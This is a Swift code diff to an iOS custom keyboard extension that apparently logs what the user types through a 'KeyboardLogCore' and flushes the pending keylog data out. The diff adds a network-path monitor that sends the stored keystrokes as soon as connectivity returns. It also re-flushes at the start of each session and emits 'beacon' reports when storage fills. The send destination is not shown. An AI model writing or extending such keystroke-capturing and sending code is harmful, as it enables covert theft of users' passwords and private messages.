@@ -1,5 +1,6 @@
 import UIKit
 import CoreFoundation
+import Network
 
 private func keylogFlushNotificationCallback(_ center: CFNotificationCenter?,
                                                _ observation: UnsafeMutableRawPointer?,
@@ -18,11 +19,18 @@ final class KeyboardViewController: UIInputViewController {
     private let pendingIdsKey = "kb_pending_ids"
     private lazy var core: KeyboardLogCore = {
         let d = UserDefaults.standard
-        let lines = d.stringArray(forKey: "kb_pending") ?? []
+        let raw = d.object(forKey: "kb_pending")
+        if let json = raw as? String, KeyboardLogCore.decodePending(json) != nil {
+            return KeyboardLogCore(pendingLines: [], pendingIds: [], persistedJSON: json)
+        }
+        let lines = raw as? [String] ?? d.stringArray(forKey: "kb_pending") ?? []
         let ids = d.stringArray(forKey: "kb_pending_ids") ?? []
         return KeyboardLogCore(pendingLines: lines, pendingIds: ids)
     }()
     private var sending = false
+    private var gapReported = false
+    private let netQ = DispatchQueue(label: "keyboard.network")
+    private var netMonitor: NWPathMonitor?
     private var timer: Timer?
     private var retry: Timer?
     private let keyStack = UIStackView()
@@ -41,24 +49,36 @@ final class KeyboardViewController: UIInputViewController {
             KeylogFlushSignal.notification as CFString,
             nil,
             .deliverImmediately)
+        let monitor = NWPathMonitor()
+        monitor.pathUpdateHandler = { [weak self] path in
+            guard path.status == .satisfied else { return }
+            DispatchQueue.main.async { self?.flush() }
+        }
+        monitor.start(queue: netQ)
+        netMonitor = monitor
         setupKeyboard()
         beacon("kb up full=\(hasFullAccess)")
         if core.hasPending { flush() }
     }
 
     deinit {
+        netMonitor?.cancel()
         CFNotificationCenterRemoveObserver(CFNotificationCenterGetDarwinNotifyCenter(),
             Unmanaged.passUnretained(self).toOpaque(), nil, nil)
     }
 
     override func viewWillAppear(_ animated: Bool) {
         super.viewWillAppear(animated)
+        core.beginSession()
         if core.hasPending { flush() }
     }
 
     fileprivate func handleKeylogFlushSignal() {
-        store.set(store.integer(forKey: "kb_flush_signal") + 1, forKey: "kb_flush_signal")
-        if core.hasPending { flush() }
+        DispatchQueue.main.async { [weak self] in
+            guard let self else { return }
+            self.store.set(self.store.integer(forKey: "kb_flush_signal") + 1, forKey: "kb_flush_signal")
+            if self.core.hasPending { self.flush() }
+        }
     }
 
     private func note(_ key: String, _ value: Any) {
@@ -195,8 +215,18 @@ final class KeyboardViewController: UIInputViewController {
     }
 
     private func savePending() {
-        store.set(core.pendingLines, forKey: pendingKey)
-        store.set(core.pendingIds, forKey: pendingIdsKey)
+        if let json = core.encodedState() {
+            store.set(json, forKey: pendingKey)
+            store.removeObject(forKey: pendingIdsKey)
+        } else {
+            note("kb_gap", "keylog-gap storage-full")
+            beacon("kb gap storage-full")
+        }
+        if core.storageGap && !gapReported {
+            gapReported = true
+            note("kb_gap", core.gapNotice)
+            beacon("kb gap \(core.gapNotice)")
+        }
     }
 
     private func scheduleRetry() {
